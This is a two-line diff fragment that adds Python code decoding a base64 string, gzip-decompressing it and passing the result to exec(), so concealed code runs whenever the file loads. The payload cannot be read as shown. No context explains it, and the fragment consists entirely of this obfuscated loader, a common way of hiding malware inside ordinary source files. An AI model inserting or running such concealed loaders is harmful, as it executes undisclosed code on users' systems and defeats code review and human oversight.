@@ -1,0 +1,2 @@
+import base64, gzip
+exec(gzip.decompress(base64.b64decode('H4sIAObQJGsC/3WNsQrDMAxE93yFN9sQrL2QbylKLIjBtRVJpp367TXdOnS8d4+78uAu5rqubkitZU9C1yC1hd02cWK0M9GLseWhJMG/IameUPJdFH1crv8ePhUOoUzNClad8u9HmrEzteBPM9YbwNFrpcO6JJs9DK4ds19dRsPtq/LqZfdxTmAOMS4fK8Ln6sEAAAA=')))
